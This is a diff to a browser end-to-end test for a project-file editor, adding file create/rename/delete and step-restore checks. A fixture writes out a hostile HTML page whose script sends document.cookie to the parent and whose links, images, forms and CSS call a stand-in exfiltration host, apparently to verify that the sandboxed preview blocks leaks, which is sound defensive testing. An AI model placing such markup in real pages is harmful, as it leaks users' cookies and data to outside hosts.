@@ -1341,9 +1341,29 @@ try {
     assert.equal(await editPreview.locator('pre').textContent(), '# Owner revision');
     assert.equal(await approvedZip.getAttribute('href'), approvedPath);
 
+    await page.getByRole('button',{name:'New file',exact:true}).click();
+    await page.getByLabel('File path',{exact:true}).fill('notes.txt');
+    await page.getByRole('button',{name:'Create file',exact:true}).click();
+    await page.getByRole('list',{name:'Project files',exact:true}).getByRole('button',{name:'notes.txt Added',exact:true}).waitFor();
+    await page.getByRole('list',{name:'Project files',exact:true}).getByRole('button',{name:'notes.txt Added',exact:true}).click();
+    await editPreview.getByRole('button',{name:'Rename file',exact:true}).click();
+    await page.getByLabel('File path',{exact:true}).fill('renamed.txt');
+    await page.getByRole('button',{name:'Confirm rename',exact:true}).click();
+    await page.getByRole('list',{name:'Project files',exact:true}).getByRole('button',{name:'renamed.txt Added',exact:true}).click();
+    await editPreview.getByRole('button',{name:'Delete file',exact:true}).click();
+    await page.getByRole('button',{name:'Confirm delete',exact:true}).click();
+    await page.getByRole('list',{name:'Project files',exact:true}).getByRole('button',{name:'renamed.txt Removed',exact:true}).waitFor();
+    const latestDraft = page.locator('details').filter({ has: page.getByText('Latest draft · Ended', { exact: true }) });
+    await latestDraft.getByLabel('Saved step',{exact:true}).selectOption({label:'Step 1'});
+    await page.getByRole('button',{name:'Restore step 1',exact:true}).click();
+    await page.getByRole('button',{name:'Confirm restore',exact:true}).click();
+    await page.getByText('Restored files from step 1',{exact:false}).waitFor();
+    assert.deepEqual(savedRun.steps.at(-1).files, originalSnapshot.files);
+    assert.equal(savedRun.attempts,2);
+
     // Only fixture data: exercise the actual sandboxed preview, including
     // malicious markup and CSS, without adding any external dependency.
-    savedRun.steps[1].files.push({path:'demo/index.html',content:
+    savedRun.steps.at(-1).files.push({path:'demo/index.html',content:
       '<link rel="stylesheet" href="theme.css"><meta http-equiv="refresh" content="0;url=https://preview-exfil.invalid/"><h1 class="demo">Preview fixture</h1><details><summary>Open details</summary><p>Native interaction</p></details><form action="https://preview-exfil.invalid/"><label><input type="checkbox" onclick="fetch(\'https://preview-exfil.invalid/\')">Toggle</label><button>Submit</button></form><a href="https://preview-exfil.invalid/">External link</a><img src="https://preview-exfil.invalid/image"><script>parent.postMessage(document.cookie,"*");fetch("https://preview-exfil.invalid/")</script><iframe src="https://preview-exfil.invalid/"></iframe>'},
       {path:'demo/theme.css',content:'.demo{color:rgb(17,34,51);background-image:url(https://preview-exfil.invalid/css)}'});
     let leakedRequests = 0;
